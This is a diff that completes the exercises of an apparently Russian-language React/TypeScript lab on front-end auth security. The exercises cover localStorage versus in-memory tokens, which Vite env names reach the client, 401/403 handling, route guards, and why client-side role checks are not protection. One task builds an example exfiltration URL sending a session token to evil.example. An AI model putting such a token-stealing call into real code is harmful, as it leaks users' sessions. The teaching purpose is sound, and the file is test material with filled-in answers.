@@ -35,14 +35,24 @@ const TOKEN = 'demo-token-anna';
 // ============================================================
 function Session() {
   const [token, setToken] = useState<string | null>(null);
-  // YOUR CODE HERE
+
+  function login() {
+    localStorage.setItem(TOKEN_KEY, TOKEN);
+    setToken(localStorage.getItem(TOKEN_KEY));
+  }
+
+  function logout() {
+    localStorage.removeItem(TOKEN_KEY);
+    setToken(null);
+  }
+
   return (
     <div className="lab">
       <div className="lab__row">
-        <button className="lab__button" type="button">
+        <button className="lab__button" type="button" onClick={login}>
           Войти
         </button>
-        <button className="lab__button" type="button">
+        <button className="lab__button" type="button" onClick={logout}>
           Выйти
         </button>
       </div>
@@ -83,8 +93,7 @@ const task1 = checkRun('Задание 1', <Session />, [
 //   https://evil.example/steal?t=<токен>
 // ============================================================
 function stealUrl(token: string): string {
-  // YOUR CODE HERE
-  return '';
+  return `https://evil.example/steal?t=${encodeURIComponent(token)}`;
 }
 const task2 = checkCalls('Задание 2', stealUrl, [
   {
@@ -99,8 +108,7 @@ const task2 = checkCalls('Задание 2', stealUrl, [
 // бандл: Vite отдаёт в клиент только имена с префиксом VITE_.
 // ============================================================
 function goesToClient(name: string): boolean {
-  // YOUR CODE HERE
-  return false;
+  return name.startsWith('VITE_') === true;
 }
 // Проверка печатает true/false строками
 const task3 = checkCalls('Задание 3', (input) => String(goesToClient(input)), [
@@ -123,8 +131,15 @@ const envNames = [
 ];
 
 function PublicSettings() {
-  // YOUR CODE HERE
-  return <ul className="lab__page" />;
+  return (
+    <ul className="lab__page">
+      {envNames.map((name) => {
+        const nameToPass = name.startsWith('VITE_');
+
+        return nameToPass && <li key={name}>{name}</li>;
+      })}
+    </ul>
+  );
 }
 const task4 = checkRender('Задание 4', <PublicSettings />, (root) => {
   const items = Array.from(root.querySelectorAll('li'), (item) =>
@@ -155,8 +170,15 @@ function ordersApi(token: string | null): ServerAnswer {
 
 function OrdersPanel({ token }: { token: string | null }) {
   const answer = ordersApi(token);
-  // YOUR CODE HERE
-  return <p className="lab__page" />;
+  if (answer.status === 401) {
+    return <p className="lab__page">{'Войдите'}</p>;
+  }
+
+  if (answer.status === 403) {
+    return <p className="lab__page">{'Нет доступа'}</p>;
+  }
+
+  return <p className="lab__page">{answer.body}</p>;
 }
 const task5 = checkRender(
   'Задание 5',
@@ -201,7 +223,9 @@ function RequireAuth({
   user: string | null;
   children: ReactNode;
 }) {
-  // YOUR CODE HERE
+  if (!user) {
+    return <>Войдите</>;
+  }
   return <>{children}</>;
 }
 const task6 = checkRender(
@@ -240,11 +264,14 @@ const task6 = checkRender(
 // ============================================================
 function MemorySession() {
   const [token, setToken] = useState<string | null>(null);
-  // YOUR CODE HERE
   return (
     <div className="lab">
       <div className="lab__row">
-        <button className="lab__button" type="button">
+        <button
+          className="lab__button"
+          type="button"
+          onClick={() => setToken(TOKEN)}
+        >
           Войти
         </button>
       </div>
@@ -284,7 +311,11 @@ const task7 = checkRun('Задание 7', <MemorySession />, [
 // «Удалить» через проверку роли в React: «не-админ её не увидит, значит,
 // удалять не сможет». Одной-двумя фразами: что ответить?
 // ============================================================
-// YOUR ANSWER HERE
+// Ответ (что ответить?):
+// Скрытие кнопки в React — это только UX, а не защита: пользователь может
+// вызвать API удаления напрямую (из консоли, curl, подделав запрос), поэтому
+// проверку роли и авторизацию нужно обязательно дублировать на сервере —
+// клиентская проверка лишь дополняет её.
 
 // ------------------------------------------------------------
 // Страница: проверки всех заданий
